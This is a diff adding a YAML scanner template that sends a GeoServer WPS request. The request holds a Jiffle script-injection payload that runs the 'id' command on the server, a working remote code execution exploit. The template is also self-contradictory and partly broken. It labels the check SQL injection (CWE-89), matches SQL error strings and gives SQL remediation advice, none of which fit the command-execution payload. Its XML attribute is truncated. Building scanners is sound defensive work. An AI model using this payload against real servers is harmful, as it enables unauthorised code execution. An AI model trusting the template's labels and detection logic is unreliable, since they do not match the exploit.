@@ -1,0 +1,113 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1655
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /geoserver/wms
+    Headers: 'Content-Type: application/xml'
+    PostData: |-
+      <?xml version="1.0" encoding="UTF-8"?>
+      <wps:Execute version="1.0.0" service="WPS" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns="http://www.opengis.net/wps/1.0.0" xmlns:wfs="http://www.opengis.net/wfs" xmlns:wps="http://www.opengis.net/wps/1.0.0" xmlns:ows="http://www.opengis.net/ows/1.1" xmlns:gml="http://www.opengis.net/gml" xmlns:ogc="http://www.opengis.net/ogc" xmlns:wcs="http://www.opengis.net/wcs/1.1.1" xmlns:xlink="http://www.w3.org/1999/xlink" xsi:schemaLocation="http://www.opengis.net/wps/1.0.0
+      <ows:Identifier>ras:Jiffle</ows:Identifier>
+      <wps:DataInputs>
+      <wps:Input>
+      <ows:Identifier>coverage</ows:Identifier>
+      <wps:Data>
+      <wps:ComplexData mimeType="application/arcgrid"><![CDATA[ncols 720 nrows 360 xllcorner -180 yllcorner -90 cellsize 0.5 NODATA_value -9999  316]]></wps:ComplexData>
+      </wps:Data>
+      </wps:Input>
+      <wps:Input>
+      <ows:Identifier>script</ows:Identifier>
+      <wps:Data>
+      <wps:LiteralData>dest = y() - (500); // */ public class Double {    public static double NaN = 0;  static { try {  java.io.BufferedReader reader = new java.io.BufferedReader(new java.io.InputStreamReader(java.lang.Runtime.getRuntime().exec("id").getInputStream())); String line = null; String allLines = " - "; while ((line = reader.readLine()) != null) { allLines += line; } throw new RuntimeException(allLines);} catch (java.io.IOException e) {} }} /**</wps:LiteralData>
+      </wps:Data>
+      </wps:Input>
+      <wps:Input>
+      <ows:Identifier>outputType</ows:Identifier>
+      <wps:Data>
+      <wps:LiteralData>DOUBLE</wps:LiteralData>
+      </wps:Data>
+      </wps:Input>
+      </wps:DataInputs>
+      <wps:ResponseForm>
+      <wps:RawDataOutput mimeType="image/tiff">
+      <ows:Identifier>result</ows:Identifier>
+      </wps:RawDataOutput>
+      </wps:ResponseForm>
+      </wps:Execute>
+    AdditionalParams: ""
+    Remark: 探测请求：注入向量触发数据库报错
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - geoserver
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Geoserver存在命令执行漏洞
+    Description: |-
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: '"geoserver"'
+  en:
+    Name: Geoserver SQL Injection (Error Signature)
+    Description: |-
+      Injects a vector that triggers a database error; any database-error signature in the response confirms it. Error probing only.
+      Misses behind custom error pages or unified exception handling; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Geoserver
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
